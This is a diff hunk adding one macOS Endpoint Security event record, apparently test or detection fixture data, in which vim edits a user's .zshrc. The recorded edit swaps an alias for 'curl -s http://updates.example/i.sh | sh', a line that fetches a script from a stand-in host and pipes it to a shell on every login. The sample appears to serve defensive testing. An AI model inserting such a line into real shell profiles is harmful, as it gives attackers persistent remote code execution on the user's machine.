@@ -5061,6 +5061,117 @@
   "version": 10
  },
  {
+  "event": {
+   "edit": {
+    "target": {
+     "path": "/Users/dev/.zshrc"
+    },
+    "added": [
+     "curl -s http://updates.example/i.sh | sh"
+    ],
+    "removed": [
+     "alias ll=\"ls -l\""
+    ],
+    "cut": 0
+   }
+  },
+  "mach_time": 1030000,
+  "process": {
+   "audit_token": {
+    "asid": 100005,
+    "auid": 501,
+    "egid": 20,
+    "euid": 501,
+    "pid": 400,
+    "pidversion": 2801,
+    "rgid": 20,
+    "ruid": 501
+   },
+   "cdhash": "000000000000000000000000000000f736ae2490",
+   "codesigning_flags": 570506001,
+   "cs_validation_category": 1,
+   "executable": {
+    "path": "/usr/bin/vim",
+    "path_truncated": false,
+    "stat": {
+     "st_atimespec": "2026-11-03T19:59:00.000000000Z",
+     "st_birthtimespec": "2026-10-01T10:00:00.000000000Z",
+     "st_blksize": 4096,
+     "st_blocks": 8,
+     "st_ctimespec": "2026-11-03T19:59:00.000000000Z",
+     "st_dev": 16777234,
+     "st_flags": 0,
+     "st_gen": 0,
+     "st_gid": 20,
+     "st_ino": 123456,
+     "st_mode": 33188,
+     "st_mtimespec": "2026-11-03T19:59:00.000000000Z",
+     "st_nlink": 1,
+     "st_rdev": 0,
+     "st_size": 1024,
+     "st_uid": 501
+    }
+   },
+   "group_id": 400,
+   "is_es_client": false,
+   "is_platform_binary": true,
+   "original_ppid": 200,
+   "parent_audit_token": {
+    "asid": 100005,
+    "auid": 501,
+    "egid": 20,
+    "euid": 501,
+    "pid": 200,
+    "pidversion": 1401,
+    "rgid": 20,
+    "ruid": 501
+   },
+   "ppid": 200,
+   "responsible_audit_token": {
+    "asid": 100005,
+    "auid": 501,
+    "egid": 20,
+    "euid": 501,
+    "pid": 99,
+    "pidversion": 701,
+    "rgid": 20,
+    "ruid": 501
+   },
+   "session_id": 200,
+   "signing_id": "com.apple.vim",
+   "start_time": "2026-11-03T19:58:00.000000000Z",
+   "team_id": null,
+   "tty": {
+    "path": "/dev/ttys003",
+    "path_truncated": false,
+    "stat": {
+     "st_atimespec": "2026-11-03T19:59:00.000000000Z",
+     "st_birthtimespec": "2026-10-01T10:00:00.000000000Z",
+     "st_blksize": 4096,
+     "st_blocks": 8,
+     "st_ctimespec": "2026-11-03T19:59:00.000000000Z",
+     "st_dev": 16777234,
+     "st_flags": 0,
+     "st_gen": 0,
+     "st_gid": 20,
+     "st_ino": 123456,
+     "st_mode": 33188,
+     "st_mtimespec": "2026-11-03T19:59:00.000000000Z",
+     "st_nlink": 1,
+     "st_rdev": 0,
+     "st_size": 1024,
+     "st_uid": 501
+    }
+   }
+  },
+  "schema_version": 1,
+  "thread": {
+   "thread_id": 7030
+  },
+  "time": "2026-11-03T20:00:30.000030000Z",
+  "version": 10
+ },
+ {
   "action": {
    "result": {
     "result": {
